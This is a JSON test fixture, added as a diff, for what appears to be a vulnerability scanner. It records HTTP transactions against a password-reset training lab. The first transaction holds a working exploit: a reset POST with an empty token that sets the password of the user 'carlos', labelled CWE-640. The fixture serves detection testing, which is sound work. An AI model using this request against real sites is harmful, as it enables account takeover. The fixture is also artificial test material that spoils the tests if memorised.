@@ -1,0 +1,114 @@
+{
+ "key": "reset-broken-logic",
+ "family": "password_reset",
+ "captured_at": "2026-12-14T21:15:44+0700",
+ "ca": [
+  {
+   "id": "dat_lai_token_rong",
+   "loai": "tx",
+   "mong_doi": [
+    "Password reset accepted without a token",
+    "Password reset trusts client-supplied account identifier"
+   ],
+   "http": 200,
+   "giao_dich": [
+    {
+     "request": {
+      "method": "POST",
+      "url": "https://0a3500bd03ab555e83b300c4003e00e5.web-security-academy.net/forgot-password?temp-forgot-password-token=",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+       "Connection": "keep-alive",
+       "Cookie": "session=[che]",
+       "Content-Length": "103",
+       "Content-Type": "application/x-www-form-urlencoded",
+       "Host": "0a3500bd03ab555e83b300c4003e00e5.web-security-academy.net"
+      },
+      "body": "temp-forgot-password-token=&username=carlos&new-password-1=Password123%21&new-password-2=Password123%21"
+     },
+     "response": {
+      "status_code": 302,
+      "length": 0,
+      "location": "/"
+     }
+    }
+   ],
+   "findings": [
+    {
+     "weakness": "Password reset accepted without a token",
+     "cwe": "CWE-640",
+     "severity": "high",
+     "confidence": 0.7
+    },
+    {
+     "weakness": "Password reset trusts client-supplied account identifier",
+     "cwe": "CWE-640",
+     "severity": "medium",
+     "confidence": 0.5
+    }
+   ]
+  },
+  {
+   "id": "yeu_cau_dat_lai",
+   "loai": "tx",
+   "mong_doi": [],
+   "http": 200,
+   "giao_dich": [
+    {
+     "request": {
+      "method": "POST",
+      "url": "https://0a3500bd03ab555e83b300c4003e00e5.web-security-academy.net/forgot-password",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+       "Connection": "keep-alive",
+       "Cookie": "session=[che]",
+       "Content-Length": "15",
+       "Content-Type": "application/x-www-form-urlencoded",
+       "Host": "0a3500bd03ab555e83b300c4003e00e5.web-security-academy.net"
+      },
+      "body": "username=wiener"
+     },
+     "response": {
+      "status_code": 200,
+      "length": 2929,
+      "location": null
+     }
+    }
+   ],
+   "findings": []
+  },
+  {
+   "id": "mo_form_dat_lai",
+   "loai": "tx",
+   "mong_doi": [],
+   "http": 200,
+   "giao_dich": [
+    {
+     "request": {
+      "method": "GET",
+      "url": "https://0a3500bd03ab555e83b300c4003e00e5.web-security-academy.net/forgot-password?temp-forgot-password-token=mmldqkt5rgk9qnp7ubqt36wqunj7t0t1",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+       "Connection": "keep-alive",
+       "Cookie": "session=[che]",
+       "Host": "0a3500bd03ab555e83b300c4003e00e5.web-security-academy.net"
+      },
+      "body": null
+     },
+     "response": {
+      "status_code": 200,
+      "length": 3480,
+      "location": null
+     }
+    }
+   ],
+   "findings": []
+  }
+ ]
+}
